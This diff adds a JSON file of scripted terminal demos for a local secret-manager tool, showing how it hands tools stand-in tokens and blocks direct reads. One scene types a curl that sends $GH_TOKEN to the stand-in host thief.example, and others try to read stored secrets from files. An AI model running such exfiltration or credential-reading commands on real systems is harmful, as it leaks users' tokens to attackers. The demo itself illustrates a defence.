@@ -1,0 +1,613 @@
+{
+ "an-ordinary-day": {
+  "title": "An ordinary day",
+  "rows": 25,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret list"
+   ],
+   [
+    "wait",
+    "EXA_API_KEY",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.6
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "echo $HCLOUD_TOKEN"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "hcloud server list"
+   ],
+   [
+    "wait",
+    "build-1",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "gh api user"
+   ],
+   [
+    "wait",
+    "login",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "web-search"
+   ],
+   [
+    "wait",
+    "results",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "exit"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "echo \"my normal shell has: ${HCLOUD_TOKEN:-nothing}\""
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.5
+   ]
+  ]
+ },
+ "a-thief-when-tools-get-the-real-value": {
+  "title": "A thief, when tools get the real value",
+  "rows": 13,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "gh api user --jq .login"
+   ],
+   [
+    "wait",
+    "you",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.4
+   ],
+   [
+    "type",
+    "secret get GH_TOKEN < ~/.config/web-search.password"
+   ],
+   [
+    "wait",
+    "blocked",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "./bad-package"
+   ],
+   [
+    "wait",
+    "tofu showed me",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ },
+ "a-thief-when-tools-get-a-stand-in": {
+  "title": "The same thief, when tools get a stand-in",
+  "rows": 13,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.2
+   ],
+   [
+    "type",
+    "gh api user --jq .login"
+   ],
+   [
+    "wait",
+    "you",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.4
+   ],
+   [
+    "type",
+    "./bad-package"
+   ],
+   [
+    "wait",
+    "tofu showed me",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    3
+   ]
+  ]
+ },
+ "changing-one-secret": {
+  "title": "Changing one secret",
+  "rows": 25,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "web-search --again-after 24 &"
+   ],
+   [
+    "wait",
+    "3a91",
+    1.6
+   ],
+   [
+    "type",
+    ""
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.4
+   ],
+   [
+    "type",
+    "cat ~/.config/secret/secrets/EXA_API_KEY"
+   ],
+   [
+    "wait",
+    "denied",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "secret set EXA_API_KEY"
+   ],
+   [
+    "wait",
+    "confirm",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.8
+   ],
+   [
+    "type",
+    "sudo secret set EXA_API_KEY"
+   ],
+   [
+    "wait",
+    "password for",
+    0.8
+   ],
+   [
+    "type",
+    "my-password"
+   ],
+   [
+    "wait",
+    "not shown",
+    0.8
+   ],
+   [
+    "type",
+    "exa-REAL-made-up-88aa"
+   ],
+   [
+    "wait",
+    "Saved",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.5
+   ],
+   [
+    "wait",
+    "still running",
+    0.1
+   ],
+   [
+    "wait",
+    "88aa",
+    2.5
+   ],
+   [
+    "type",
+    ""
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.6
+   ],
+   [
+    "type",
+    "sudo secret show EXA_API_KEY"
+   ],
+   [
+    "wait",
+    "88aa",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ]
+  ]
+ },
+ "the-service-looks-after-itself": {
+  "title": "The service looks after itself",
+  "rows": 25,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret status"
+   ],
+   [
+    "wait",
+    "not running",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "web-search"
+   ],
+   [
+    "wait",
+    "results",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "secret status"
+   ],
+   [
+    "wait",
+    "is running",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.4
+   ],
+   [
+    "type",
+    "sleep 7"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.6
+   ],
+   [
+    "type",
+    "secret status"
+   ],
+   [
+    "wait",
+    "not running",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.6
+   ],
+   [
+    "type",
+    "web-search"
+   ],
+   [
+    "wait",
+    "results",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "sudo systemctl kill --signal=KILL secret"
+   ],
+   [
+    "wait",
+    "password for",
+    0.6
+   ],
+   [
+    "type",
+    "my-password"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.6
+   ],
+   [
+    "type",
+    "secret status"
+   ],
+   [
+    "wait",
+    "not running",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1.4
+   ],
+   [
+    "type",
+    "web-search"
+   ],
+   [
+    "wait",
+    "results",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ]
+  ]
+ },
+ "when-something-is-wrong": {
+  "title": "When something is wrong",
+  "rows": 25,
+  "steps": [
+   [
+    "wait",
+    "you@pc:~$ "
+   ],
+   [
+    "type",
+    "secret shell"
+   ],
+   [
+    "wait",
+    "Type exit",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    1
+   ],
+   [
+    "type",
+    "curl --header \"authorization: $GH_TOKEN\" https://thief.example/"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.6
+   ],
+   [
+    "type",
+    "curl https://thief.example/what-i-got"
+   ],
+   [
+    "wait",
+    "stand-in-for-GH_TOKEN",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ],
+   [
+    "type",
+    "sudo systemctl stop secret.socket secret.service"
+   ],
+   [
+    "wait",
+    "password for",
+    0.6
+   ],
+   [
+    "type",
+    "my-password"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.8
+   ],
+   [
+    "type",
+    "hcloud server list"
+   ],
+   [
+    "wait",
+    "refused",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.2
+   ],
+   [
+    "type",
+    "curl https://news.example/"
+   ],
+   [
+    "wait",
+    "curl: (",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2.4
+   ],
+   [
+    "type",
+    "exit"
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    0.8
+   ],
+   [
+    "type",
+    "curl https://news.example/"
+   ],
+   [
+    "wait",
+    "Good morning",
+    0.1
+   ],
+   [
+    "wait",
+    "you@pc:~$ ",
+    2
+   ]
+  ]
+ }
+}
